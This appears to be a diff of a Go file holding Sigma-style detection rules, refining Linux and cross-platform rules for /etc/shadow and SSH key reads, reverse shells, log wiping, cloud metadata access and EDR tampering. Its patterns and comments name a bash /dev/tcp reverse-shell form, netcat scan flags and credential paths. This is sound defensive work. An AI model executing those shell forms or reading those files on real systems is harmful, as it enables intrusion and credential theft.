@@ -577,7 +577,25 @@ detection:
   selection:
     TargetFilename|contains:
       - /etc/shadow
-  condition: selection
+    # **操作を見ること。** これが無かった間、このルールは「/etc/shadow を
+    # 名前に含むファイルイベント」すべてに当たっていた —— 書き込みも、
+    # 対応表に無いだけの操作も、読み取りと同じ扱いで "Suspicious Read" を
+    # 出していた。エージェント側は IN_ACCESS 監視で読み取りを拾っているのに、
+    # その "access" が proto の値を持たず UNSPECIFIED に落ちていたため、
+    # **読み取りかどうかを見分ける材料がそもそも届いていなかった**
+    # (proto に FILE_ACTION_ACCESS を追加して解消)。
+    Operation: FILE_ACTION_ACCESS
+  # Debian / Ubuntu のパッケージ更新。dpkg-preconfigure は debconf を通じて
+  # shadow を読むので、自動更新でパッケージが入るたびに 1 件鳴っていた
+  # （検証 EC2 で 60 日の 36 件中 30 件、2026-12-26 実測）。
+  #
+  # Linux の file イベントに届くのは comm（15 文字で切れる）だけで、実行ファイルの
+  # 場所は無い。名前は騙れるので、**完全一致と root に絞る**。修飾子の無い条件は
+  # このエンジンでは部分一致なので、|re で両端を留める。
+  filter_dpkg_preconfigure:
+    ProcessName|re: '^dpkg-preconfigu(?:re)?$'
+    User|re: '^root$'
+  condition: selection and not filter_dpkg_preconfigure
 falsepositives:
   - Shadow password management tools (passwd, chpasswd, useradd)
 `,
@@ -604,7 +622,10 @@ detection:
       - modified
       - create
       - created
-  condition: selection
+  # initramfs-tools が起動イメージを組む作業場所の写し。本物の /etc/passwd ではない。
+  initramfs_copy:
+    TargetFilename|re: '^/var/tmp/mkinitramfs_[A-Za-z0-9]{6}/etc/passwd$'
+  condition: selection and not initramfs_copy
 falsepositives:
   - useradd/adduser などのシステム管理コマンド
 `,
@@ -612,7 +633,12 @@ falsepositives:
 	// ── Linux – T1059.004: Bash リバースシェル ───────────────
 	`
 title: Bash リバースシェルの試み
-description: bash の /dev/tcp または stdout リダイレクトを使ったリバースシェル接続パターンを検知する。
+description: >-
+  bash の /dev/tcp・/dev/udp をシェルの標準入出力に結び付ける形（リバースシェル）を
+  検知する。**ソケットに触れただけでは発火しない。** 実際の応答側は
+  "bash -i >& /dev/tcp/h/p 0>&1" のようにシェルの stdio をソケットへ束ねるので、
+  その痕跡（対話シェル・0>&1・exec の <> 読み書きオープン）を併せて要求する。
+  疎通確認の "echo > /dev/tcp/h/p" は束ねないので鳴らない。
 status: stable
 level: critical
 tags:
@@ -622,13 +648,25 @@ logsource:
   product: linux
   category: process_creation
 detection:
-  selection:
+  socket:
     CommandLine|contains:
       - /dev/tcp/
       - /dev/udp/
-      - bash -i >&
+  # シェルの stdio がソケットに束ねられている痕跡。
+  # "<>/dev/tcp/" は読み書きオープンで、疎通確認（">" だけ）とは形が違う。
+  binds_stdio:
+    CommandLine|contains:
       - "0>&1"
-  condition: selection
+      - "0<&1"
+      - "<>/dev/tcp/"
+      - "<>/dev/udp/"
+      - "<&196"
+  interactive_shell:
+    CommandLine|contains:
+      - bash -i
+      - sh -i
+      - zsh -i
+  condition: socket and (binds_stdio or interactive_shell)
 falsepositives:
   - 承認済みペネトレーションテスト
 `,
@@ -699,9 +737,14 @@ detection:
       - "base64 -d"
       - "base64 --decode"
       - "| base64"
-  condition: selection
+  filter_apt_key:
+    AncestorImages|contains: /usr/bin/apt-key
+  filter_apt_gpgv:
+    AncestorImages|contains: /usr/lib/apt/methods/gpgv
+  condition: selection and not (filter_apt_key and filter_apt_gpgv)
 falsepositives:
   - 正規のデプロイスクリプト
+  - apt-key（apt の gpgv 経由）が ASCII 形式の鍵を読むときの base64 -d。先祖に apt-key と gpgv の両方がいるときだけ除外する（2026-11-05 検証 EC2: 自動更新と Patch Manager で 1 日 1〜2 回）
 `,
 
 	// ── Linux – T1095: Netcat リバースシェル ─────────────────
@@ -3332,7 +3375,11 @@ tags:
   - attack.t1552.004
   - attack.credential_access
 logsource:
-  product: windows
+  # No product: the CommandLine list is half POSIX (ls -r, find /, id_rsa,
+  # id_dsa) and half Windows (dir /s, Get-ChildItem). The windows label it
+  # carried would gate away exactly the POSIX half — measured firing twice on
+  # Linux in 30 days. Note: no backticks in these comments, the rule is a Go
+  # raw string literal.
   category: process_creation
 detection:
   harvest:
@@ -4176,6 +4223,11 @@ detection:
       - /.ssh/id_dsa
       - /.ssh/id_ecdsa
       - /.ssh/id_ed25519
+    # **読み取りだけを見る。** /home はディレクトリ監視の対象なので、操作を
+    # 見ないと ssh-keygen で鍵を作る・書き換えるだけで「Read」が鳴る
+    # （Suspicious Read of /etc/shadow と同じ欠陥。読み取りは IN_ACCESS 監視が
+    # FILE_ACTION_ACCESS として送る）。
+    Operation: FILE_ACTION_ACCESS
   condition: selection
 falsepositives:
   - ssh/scp legitimately using the key (correlate with destination)
@@ -4642,7 +4694,11 @@ detection:
     CommandLine|contains:
       - '> /var/log/'
       - ': > /var/log'
-  condition: rm_logs or truncate_logs or journal or redirect
+  # Amazon Inspector が自分の検査ログ 1 種類を消す（SSM 経由、2026-12-26 実測）。
+  # 引数がそのログだけのときに限る。他のパスが 1 つでも混ざれば鳴る。
+  filter_inspector_own_log:
+    CommandLine|re: '^(?:/usr/bin/|/bin/)?rm -f(?: /var/log/amazon/inspector/scitor\.log[A-Za-z0-9_.*-]*)+$'
+  condition: (rm_logs and not filter_inspector_own_log) or truncate_logs or journal or redirect
 falsepositives:
   - Aggressive log-rotation or cleanup scripts (rare for direct rm of /var/log)
 `,
@@ -4891,7 +4947,10 @@ tags:
   - attack.t1090.003
   - attack.command_and_control
 logsource:
-  product: windows
+  # No product: the detection is cross-platform on purpose (Image|endswith lists
+  # /tor next to \tor.exe, and .onion is OS-agnostic). It was labelled windows,
+  # and now that logsource.product gates builtins the label would silently drop
+  # the Linux half — measured firing 3 times on Linux in 30 days.
   category: process_creation
 detection:
   tor_binary:
@@ -4995,7 +5054,11 @@ detection:
     CommandLine|contains|all:
       - .timer
       - /systemd/system/
-  condition: systemctl_timer or write_timer
+  # 状態を見るだけの操作（list-timers・status・show など）は外す。動詞より前に置けるのは
+  # 値を取らないオプションだけにする（--host の値に status と書いて enable を隠せないように）。
+  systemctl_read:
+    CommandLine|re: '^(/usr)?(/bin/)?systemctl( --(quiet|system|user|no-pager|no-legend|all|full))* (list-timers|status|show|cat|is-active|is-enabled|is-failed)( |$)'
+  condition: (systemctl_timer and not systemctl_read) or write_timer
 falsepositives:
   - Legitimate software installing systemd timers
 `,
@@ -5091,7 +5154,8 @@ tags:
   - attack.t1027.004
   - attack.defense_evasion
 logsource:
-  product: linux
+  # No product: the compiler list carries \csc.exe and \cl.exe alongside the
+  # POSIX gcc/cc/clang, so the linux label would gate away the Windows half.
   category: process_creation
 detection:
   compiler:
@@ -5154,7 +5218,8 @@ tags:
   - attack.t1059.006
   - attack.execution
 logsource:
-  product: linux
+  # No product: the description says cross-platform and the Image list includes
+  # \python.exe, so the linux label contradicts the rule's own intent.
   category: process_creation
 detection:
   python:
@@ -5537,7 +5602,9 @@ tags:
   - attack.initial_access
   - attack.execution
 logsource:
-  product: linux
+  # No product: w3wp/cmd.exe/powershell.exe sit next to httpd/apache2//bash in
+  # the same selection — this is the Windows web-shell case as much as the Linux
+  # one, and the linux label would gate the Windows half away.
   category: process_creation
 detection:
   webserver:
@@ -5926,9 +5993,7 @@ detection:
       - /zmap
       - /rustscan
   ncscan:
-    CommandLine|contains|all:
-      - nc
-      - -z
+    CommandLine|re: '(?i)(?:^|[^a-z0-9])(?:nc(?:\.traditional|\.openbsd)?|ncat|netcat)\s(?:[^|;&]*\s)?-[a-z0-9]*z'
   condition: scanners or ncscan
 falsepositives:
   - Authorised vulnerability scanning / asset inventory
@@ -5952,13 +6017,19 @@ detection:
       - falcon-sensor
       - crowdstrike
       - sentinelone
+      # sentinel-agent is SentinelOne's Linux service name and a different
+      # string from "sentinelone". Ported here from the same-titled rulepack
+      # rule, which was the only side that had it, before retiring it (P4-28).
+      - sentinel-agent
       - carbon-black
       - cbagent
       - osqueryd
       - clamscan
       - wazuh
       - ossec
-  condition: selection
+  go_toolchain:
+    Image|re: '(?i)[/\\]pkg[/\\]tool[/\\][a-z0-9_]+[/\\](?:compile|link|asm|cgo|vet|cover)(?:\.exe)?$'
+  condition: selection and not go_toolchain
 falsepositives:
   - Monitoring agents performing self health-checks
 `,
@@ -6165,9 +6236,17 @@ detection:
       - "/latest/meta-data"
       - "/computeMetadata/"
       - "Metadata-Flavor"
-  condition: tool and target
+  cloud_agent:
+    AncestorImages|contains:
+      - /var/lib/amazon/ssm/
+      - /usr/bin/amazon-ssm-agent
+      - /snap/amazon-ssm-agent/
+      - /var/lib/cloud/
+      - /opt/aws/amazon-cloudwatch-agent
+  condition: tool and target and not cloud_agent
 falsepositives:
-  - Legitimate cloud-init / instance bootstrap tooling
+  - クラウド管理エージェントの起動でも、上の系統一覧に無い経路から
+    metadata を引くもの (独自の bootstrap スクリプト等)
 `,
 
 	// ── T1613 – Container and Resource Discovery ───────────────
@@ -6890,7 +6969,16 @@ detection:
       - "dscacheutil -q user"
       - "dscl . -read /Users"
       - "dscl . list /Users"
-  condition: dscl_list or dscl_read
+  # Group enumeration is the same T1087.001 reconnaissance step
+  # (dscl . -list /Groups, dscacheutil -q group). Ported here from the
+  # same-titled rulepack rule before retiring it (P4-28).
+  dscl_groups:
+    CommandLine|contains|all:
+      - dscl
+      - "/Groups"
+  dscacheutil_groups:
+    CommandLine|contains: "dscacheutil -q group"
+  condition: dscl_list or dscl_read or dscl_groups or dscacheutil_groups
 falsepositives:
   - Administrative user management / directory tooling
 `,
@@ -8251,6 +8339,25 @@ tags:
   - attack.t1552.005
   - attack.credential_access
 detection:
+  tool:
+    Image|endswith:
+      - /curl
+      - /wget
+      - /python
+      - /python3
+      - /perl
+      - /ruby
+      - /php
+      - /node
+      - /busybox
+      - /nc
+      - /ncat
+      - /socat
+      - \powershell.exe
+      - \pwsh.exe
+      - \curl.exe
+      - \certutil.exe
+      - \bitsadmin.exe
   endpoint:
     CommandLine|contains:
       - 169.254.169.254
@@ -8263,9 +8370,16 @@ detection:
       - /computeMetadata/
       - /metadata/instance
       - meta-data
-  condition: endpoint and intent
+  cloud_agent:
+    AncestorImages|contains:
+      - /var/lib/amazon/ssm/
+      - /usr/bin/amazon-ssm-agent
+      - /snap/amazon-ssm-agent/
+      - /var/lib/cloud/
+      - /opt/aws/amazon-cloudwatch-agent
+  condition: tool and endpoint and intent and not cloud_agent
 falsepositives:
-  - Instance bootstrap / cloud-init or monitoring agents that query metadata by shell
+  - 上の系統一覧に無い経路から metadata を引く bootstrap / 監視エージェント
 `,
 	// ── T1562.008 – cloud logging disabled (control plane) ──
 	`
